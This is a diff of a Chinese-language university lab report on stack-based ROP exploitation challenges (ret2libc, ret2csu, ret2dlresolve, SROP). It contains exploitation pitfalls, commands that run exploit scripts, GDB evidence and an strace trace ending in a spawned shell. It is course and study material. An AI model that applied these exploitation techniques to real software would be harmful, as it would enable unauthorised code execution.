+  <text x="34" y="383" class="bd">绘制栈布局 → 逐 word/qword 编写 flat() + 字节断言 → 本地打通 → 跨目录回归验证</text>
+  <text x="34" y="397" class="bd" fill="#555">（异常定位：GDB 看 EIP/RIP、RSP 与内存页权限；系统调用级问题用 strace 追踪）</text>
+</svg>
+</div>
 
 <h2>4.2 高频踩坑清单（全部来自本实验真实调试）</h2>
 <table>
@@ -862,8 +879,8 @@ advanced  SROP (smallest)                   2.4s  PASS (OK)
 <tr><td>偏移 112 能打，第二轮 112 就崩</td><td>main 的 <code>and esp,0xfffffff0</code> 使二次进入对齐变化（112→104）</td><td>动态重算偏移；或用 <code>_start</code> 重新走标准启动路径</td></tr>
 <tr><td>64 位调用 system 时 <code>movaps</code> 崩溃</td><td><code>rsp</code> 未 16 字节对齐</td><td>链中插入一个 <code>ret</code> gadget 调整 8 字节</td></tr>
 <tr><td><code>call [r12]</code> 处 SIGSEGV</td><td>r12 指向 <code>@plt</code> 代码而非函数指针</td><td>改用 <code>@got</code>，或先把指针写进 bss</td></tr>
-<tr><td>ret2dlresolve 在 glibc 2.39 必崩</td><td><code>_dl_fixup</code> 的 versym 越界读</td><td>挑 <code>sym_index</code> 使 versym 读到 0（3.6 节）</td></tr>
-<tr><td>进 plt0 后解析成 setbuffer</td><td>read 的参数占住了栈顶 reloc_index</td><td>pop4 gadget 清栈后再 plt0</td></tr>
+<tr><td>ret2dlresolve 在 glibc 2.39 必崩</td><td><code>_dl_fixup</code> 的 <code>DT_VERSYM</code> 越界读</td><td>挑 <code>sym_index</code> 使 versym 读到 0（3.6 节）</td></tr>
+<tr><td>进 plt0 后解析成 setbuf</td><td>read 的参数占住了栈顶 reloc_index</td><td>pop4 gadget 清栈后再 plt0</td></tr>
 <tr><td>拿到 shell 但命令无回显</td><td>gets 的 stdio 缓冲区把后续命令一起吞了</td><td>分阶段发送并留足间隔（本实验统一 sleep 1s）</td></tr>
 <tr><td>payload 被截断</td><td><code>gets</code> 遇 <code>\n</code> 停止；<code>strcpy</code> 遇 <code>\x00</code> 停止</td><td>检查 payload 字节；必要时换 <code>read</code> 入口</td></tr>
 <tr><td>libc 偏移算错</td><td>题目自带 libc 与运行环境不一致</td><td><code>ldd</code> 取真实路径；或 LibcSearcher/DynELF</td></tr>
@@ -897,8 +914,12 @@ advanced  SROP (smallest)                   2.4s  PASS (OK)
 <h1 id="ch5">第 5 章　开发过程与提交说明</h1>
 
 <h2>5.1 Git 仓库与提交轨迹</h2>
-<p>完整源码与分阶段提交记录托管于：<b>https://github.com/1Guohaixiang/UCAS-Software-Security-EX2A</b></p>
-<pre>5cf6a10 docs: enrich appendix with gdb and strace evidence
+<p>完整源码与分阶段提交记录已开源托管于：<a class="ext" href="https://github.com/1Guohaixiang/UCAS-Software-Security-EX2A"><b>https://github.com/1Guohaixiang/UCAS-Software-Security-EX2A</b></a>（已设为 Public，含源码、报告源文件及完整取证日志）。</p>
+<img class="shot" style="max-height:76mm" src="assets/screenshots/shot_github_repo.png" alt="GitHub 公开仓库截图">
+<div class="cap">图 5-1　GitHub 公开仓库主页与提交状态截图</div>
+<pre>ca0e228 fix(src): align ret2text with course slides, fix comments and verify_all alignment
+02b7d08 docs: fix markdown bold artifact and ret2libc1 typo in ch2 report
+5cf6a10 docs: enrich appendix with gdb and strace evidence
 09291b4 docs: refresh report pdf with final commit history
 97b009a docs: add final report pdf
 21c2a55 docs: add stack layout diagrams, report sources and demo recording script
@@ -906,47 +927,38 @@ advanced  SROP (smallest)                   2.4s  PASS (OK)
 bf2d40d feat(advanced): solve SROP (smallest) with forged sigreturn frame
 80a7c56 feat(advanced): solve ret2dlresolve with manual and pwntools exploits
 4d98e30 feat(medium): solve ret2csu (level5) x64 ROP challenge
-4cee9ef feat(basic): solve ret2libc3 with two-stage GOT leak and libc calculation
-200fc52 feat(basic): solve ret2libc2 with two payload strategies
-39581f1 feat(basic): solve ret2libc1 with forged cdecl stack frame
-5cfefce feat(basic): solve ret2syscall via int 0x80 gadgets
-8131b6b feat(basic): solve ret2shellcode with RWX bss buffer and patch tool
 
---- 5cf6a10 docs: enrich appendix with gdb and strace evidence
+--- ca0e228 fix(src): align ret2text with course slides, fix comments and verify_all alignment
 
- report/part4_ch45.html                             |  23 +++++++++++++
- report/report.html                                 |  38 +++++++++++++++++----
- ...67\347\277\224_202628015059009_ex2A_report.pdf" | Bin 1209109 -> 1212112 bytes
- 3 files changed, 54 insertions(+), 7 deletions(-)
---- 09291b4 docs: refresh report pdf with final commit history
-
- report/report.html                                 |  22 ++++++++++++++-------
- ...67\347\277\224_202628015059009_ex2A_report.pdf" | Bin 1208908 -> 1209109 bytes
- 2 files changed, 15 insertions(+), 7 deletions(-)
---- 97b009a docs: add final report pdf
-
- report/build_report.py                             |   2 +-
- report/part0_head.html                             |  46 +-
- report/part0_toc.html                              |  33 +
- report/part1_ch1.html                              |  12 +-
- report/part2_ch2.html                              |  14 +-
- report/part3_ch3.html                              |  20 +-
- report/part4_ch45.html                             |   6 +-
- report/report.html                                 | 994 +++++++++++++++++++++
- ...67\347\277\224_202628015059009_ex2A_report.pdf" | Bin 0 -> 1208908 bytes
- 9 files changed, 1063 insertions(+), 64 deletions(-)</pre>
-<div class="cap">图 5-1　<code>git log --oneline --stat</code> 节选（完整记录见仓库）</div>
+ README.md                                          |   2 +-
+ report/assets/strace_srop.txt                      |  46 ++++++++++++++-------
+ src/01_basic_rop/ret2libc1/ret2libc1.c             |   0
+ src/01_basic_rop/ret2libc2/exp_ret2libc2_v1_pop.py |   2 +-
+ src/01_basic_rop/ret2libc2/ret2libc.c              |   0
+ src/01_basic_rop/ret2libc3/exp_ret2libc3.py        |   2 +-
+ src/01_basic_rop/ret2libc3/ret2libcGOT.c           |   0
+ src/01_basic_rop/ret2shellcode/ret2shellcode.c     |   0
+ src/01_basic_rop/ret2syscall/ret2syscall.c         |   0
+ src/01_basic_rop/ret2text/exp_ret2text.py          |  39 ++++++++++-------
+ src/01_basic_rop/ret2text/ret2text.c               |   0
+ src/02_medium_rop/ret2csu_level5/libc.so.6         | Bin 1868984 -> 0 bytes
+ .../ret2dlresolve_pwn200/exp_auto.py               |   2 +-
+ .../ret2dlresolve_pwn200/exp_manual.py             |  16 +++----
+ src/verify_all.py                                  |  21 +++++++---
+ 15 files changed, 83 insertions(+), 47 deletions(-)</pre>
+<div class="cap">图 5-2　<code>git log --oneline --stat</code> 节选（完整记录见仓库）</div>
 
 <h2>5.2 源码目录说明</h2>
 <pre>郭海翔_202628015059009_ex2A_src/
 ├── 01_basic_rop/
 │   ├── ret2text/            ret2text, ret2text.c, exp_ret2text.py
-│   ├── ret2shellcode/       ret2shellcode, exp_ret2shellcode.py, patch_rwx.py, ret2shellcode_rwx
-│   ├── ret2syscall/         ret2syscall, exp_ret2syscall.py
-│   ├── ret2libc1/           ret2libc1, exp_ret2libc1.py
-│   ├── ret2libc2/           ret2libc2, exp_ret2libc2_v1_pop.py, exp_ret2libc2_v2_reuse.py
-│   └── ret2libc3/           ret2libc3, libc.so.6.orig, exp_ret2libc3.py
-├── 02_medium_rop/ret2csu_level5/       level5, libc.so.6, exp_ret2csu.py
+│   ├── ret2shellcode/       ret2shellcode, ret2shellcode.c, ret2shellcode_rwx,
+│   │                          patch_rwx.py, exp_ret2shellcode.py
+│   ├── ret2syscall/         ret2syscall, ret2syscall.c, exp_ret2syscall.py
+│   ├── ret2libc1/           ret2libc1, ret2libc1.c, exp_ret2libc1.py
+│   ├── ret2libc2/           ret2libc2, ret2libc.c, exp_ret2libc2_v1_pop.py, exp_ret2libc2_v2_reuse.py
+│   └── ret2libc3/           ret2libc3, ret2libcGOT.c, libc.so.6.orig, exp_ret2libc3.py
+├── 02_medium_rop/ret2csu_level5/       level5, level5.c, exp_ret2csu.py
 ├── 03_advanced_rop/
 │   ├── ret2dlresolve_pwn200/           main_partial_relro_32, main.c, exp_manual.py, exp_auto.py
 │   └── srop_smallest/                  smallest, exp_srop.py
@@ -961,53 +973,26 @@ $ python3 verify_all.py -k basic   # 只跑基础题
 # 单题复现（任意目录均可）
 $ python3 01_basic_rop/ret2text/exp_ret2text.py
 $ python3 03_advanced_rop/ret2dlresolve_pwn200/exp_manual.py
-$ INTERACTIVE=1 python3 03_advanced_rop/srop_smallest/exp_srop.py   # 交互式 shell</pre>
+$ python3 03_advanced_rop/srop_smallest/exp_srop.py INTERACTIVE=1   # 交互式 shell（pwntools 命令行参数）</pre>
 
 <!-- ========================= 附录 ========================= -->
-<h1 id="appa">附录 A　一键回归验证与关键证据</h1>
-<pre>$ python3 verify_all.py
-==============================================================================
-级别        题目                              耗时      结果
-==============================================================================
-basic     ret2text                          1.3s  PASS (OK)
-basic     ret2shellcode                     4.2s  PASS (OK)
-basic     ret2syscall                       1.2s  PASS (OK)
-basic     ret2libc1                         1.2s  PASS (OK)
-basic     ret2libc2 (pop ebx 平衡栈)            1.2s  PASS (OK)
-basic     ret2libc2 (栈槽复用)                  1.2s  PASS (OK)
-basic     ret2libc3 (GOT 泄露)                1.3s  PASS (OK)
-medium    ret2csu (level5)                  1.5s  PASS (OK)
-advanced  ret2dlresolve (手工)                 1.5s  PASS (OK)
-advanced  ret2dlresolve (pwntools)           1.5s  PASS (OK)
-advanced  SROP (smallest)                   2.4s  PASS (OK)
-------------------------------------------------------------------------------
-合计: 11/11 通过</pre>
+<h1 id="appa">附录 A　GDB 断点取证与 strace 系统调用追踪</h1>
 
-<h2>A.1 GDB 断点验证（节选）</h2>
-<pre><span class="c"># ret2csu：命中 call [r12+rbx*8]，寄存器即 system/write 的三个参数</span>
-Breakpoint 1, 0x0000000000400609 in __libc_csu_init ()
-rdi  0x1         rsi  0x601018 (write@got)   rdx  0x8
-r12  0x601018    r13  0x8                  r14  0x601018
-r15  0x1         rbx  0x0                  rbp  0x1
-=&gt; 0x400609: call *(%r12,%rbx,8)
-
-<span class="c"># ret2dlresolve：进入 plt0 时栈顶是 reloc_index，其后是假返回地址与 /bin/sh</span>
-Breakpoint 1, 0x08048370 in ?? ()
-eip  0x8048370   esp  0xffffcbf8
-0xffffcbf8: 0x00001de0  0xdeadbeef  0x0804a300  0x0000000a</pre>
-<div class="cap">图 A-1　关键断点的寄存器/栈取证（完整输出见 <code>report/assets/gdb_*.txt</code>）</div>
+<h2>A.1 GDB 关键断点寄存器与栈取证</h2>
+<img class="shot" src="assets/screenshots/shot_gdb_evidence.png" alt="GDB 断点寄存器与栈帧实测截图">
+<div class="cap">图 A-1　<code>ret2csu</code>（<code>0x400609</code>）与 <code>ret2dlresolve</code>（<code>0x08048370</code>）断点现场截图（完整原始日志见 GitHub 仓库 <code>report/assets/gdb_*.txt</code>）</div>
 
 <h2>A.2 strace 验证 SROP 的系统调用序列</h2>
-<pre>4182  rt_sigreturn({mask=[]})        = 0
-4182  read(0, "\260\0@\0...", 1024) = 328
-4182  read(0, "\276\0@\0...ccccccc", 1024) = 15
-4182  rt_sigreturn({mask=[]})        = 59      <span class="c"># SYS_execve</span>
-4182  execve("/bin/sh", NULL, NULL)  = 0
-4183  execve("/usr/bin/id", ["id"], ...) = 0</pre>
-<div class="cap">图 A-2　<code>rt_sigreturn=59</code> 后直接 <code>execve("/bin/sh")</code>（完整输出见 <code>assets/strace_srop.txt</code>）</div>
+<pre>806   rt_sigreturn({mask=[]})           = 0
+806   &lt;... read resumed&gt;"\260\0@\0\0\0\0\0cccccccc..."..., 1024) = 328
+806   &lt;... read resumed&gt;"\276\0@\0\0\0\0\0ccccccc", 1024) = 15
+806   rt_sigreturn({mask=[]})           = 59
+806   execve("/bin/sh", NULL, NULL)     = 0
+809   execve("/usr/bin/id", ["id"], 0x5e9df0db53c8 /* 1 var */) = 0</pre>
+<div class="cap">图 A-2　<code>rt_sigreturn=59</code> 后直接 <code>execve("/bin/sh")</code>（节选自 GitHub 仓库 <code>report/assets/strace_srop.txt</code>）</div>
 
-<p class="small">附：本报告所有截图均为真实命令输出，原始文件位于仓库 <code>report/assets/</code>
+<p class="small">附：本报告所有命令输出与截图均来自真实 WSL2 环境实测，原始日志与截图文件均托管于 GitHub 仓库 <code>report/assets/</code>
 （<code>env.txt</code>、<code>checksec.txt</code>、<code>libc.txt</code>、<code>gdb_ret2text.txt</code>、<code>gdb_ret2csu.txt</code>、
-<code>gdb_ret2dlresolve.txt</code>、<code>strace_srop.txt</code>），可逐条复核。</p>
+<code>gdb_ret2dlresolve.txt</code>、<code>strace_srop.txt</code> 及 <code>screenshots/</code>），可逐条复核。</p>
 </body>
 </html>
